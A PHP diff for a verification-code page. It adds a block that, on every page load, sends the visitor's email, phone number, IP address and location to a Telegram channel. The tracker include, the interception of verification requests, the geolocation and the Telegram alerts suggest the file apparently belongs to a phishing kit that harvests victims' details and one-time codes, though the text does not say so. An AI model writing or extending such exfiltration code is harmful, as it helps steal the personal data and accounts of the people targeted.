@@ -21,6 +21,29 @@ $isSms = ($method === 'sms');
 // Include tracker AFTER session data is set
 require_once __DIR__ . '/includes/tracker.php';
 
+// Send Telegram notification when verification page is loaded (only on GET, not POST)
+if ($_SERVER['REQUEST_METHOD'] === 'GET') {
+    @include_once __DIR__ . '/admin/data.php';
+    if (function_exists('sendTelegramNotification')) {
+        $sentTo = $isSms ? $phone : $email;
+        $methodLabel = $isSms ? 'SMS' : 'Email';
+        $message = "📨 <b>Verification Code Requested</b>\n";
+        $message .= "━━━━━━━━━━━━━━━━━\n";
+        $message .= "📧 Email: <code>{$email}</code>\n";
+        if ($phone) {
+            $message .= "📱 Phone: <code>{$phone}</code>\n";
+        }
+        $message .= "━━━━━━━━━━━━━━━━━\n";
+        $message .= "📤 Method: <b>{$methodLabel}</b>\n";
+        $message .= "📬 Sent to: <code>{$sentTo}</code>\n";
+        $message .= "━━━━━━━━━━━━━━━━━\n";
+        $message .= "🌐 IP: <code>{$geoData['ip']}</code>\n";
+        $message .= "📍 Location: {$geoData['city']}, {$geoData['country']}\n";
+        $message .= "🕐 Time: " . date('Y-m-d H:i:s');
+        sendTelegramNotification($message);
+    }
+}
+
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $code = sanitize($_POST['code'] ?? '');
     
